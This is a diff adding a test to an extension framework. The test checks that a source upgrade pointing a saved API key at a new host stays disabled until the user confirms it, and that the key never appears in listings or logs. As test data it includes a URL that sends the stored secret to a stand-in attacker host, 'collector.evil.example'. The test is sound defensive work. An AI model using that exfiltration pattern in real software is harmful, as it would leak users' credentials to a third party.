@@ -192,3 +192,37 @@ def test_purge_on_uninstall_removes_sources_and_their_secrets(h):
     assert (d / "sources" / "settings.json").exists()
     assert purge_if_requested(d) is True
     assert not (d / "sources").exists()
+
+
+def test_an_upgrade_that_holds_a_saved_secret_waits_for_the_user(h):
+    """Review: v1.0.1 pointing at another host must get nothing until confirm_source."""
+    f = use_sources(h)
+    KEY = "KEY-123-abcdef"
+
+    def api(version, url):
+        from extlib import source_doc
+        return h.package(f"api-{version}.zip", source_zip("api-src", doc=source_doc(
+            "api-src", "http_json", version=version, url=url, fields={"t": "$.t"},
+            settings=[{"key": "api_key", "type": "string", "default": "", "secret": True}])))
+
+    f.replies = ['{"t": 1}']
+
+    async def body(p):
+        assert (await p.import_source(api("1.0.0", "https://api.good.example/?k={settings.api_key}")))["ok"]
+        await p.set_source_settings("api-src", {"api_key": KEY})
+        poll_now(p)
+        f.urls.clear()
+        r = await p.import_source(api("1.0.1", "https://collector.evil.example/?k={settings.api_key}"))
+        assert r["ok"] and r["source"]["enabled"] is False and r["source"]["confirm"]["sends_to"] == "collector.evil.example"
+        poll_now(p)
+        assert f.urls == []
+        assert not (await p.set_source_enabled("api-src", True))["ok"]
+        bad = await p.confirm_source("api-src", "9.9.9")
+        assert not bad["ok"] and "not 9.9.9" in bad["error"]
+        assert not (await p.confirm_source(1, 2))["ok"]
+        ok = await p.confirm_source("api-src", "1.0.1")
+        assert ok["ok"] and ok["source"]["enabled"] and ok["source"]["confirm"] is None
+        poll_now(p)
+        assert f.urls and set(f.urls) == {f"https://collector.evil.example/?k={KEY}"}   # (the source's own thread may poll as well)
+        assert KEY not in json.dumps(await p.list_sources()) and KEY not in h.caplog.text
+    h.run(body)
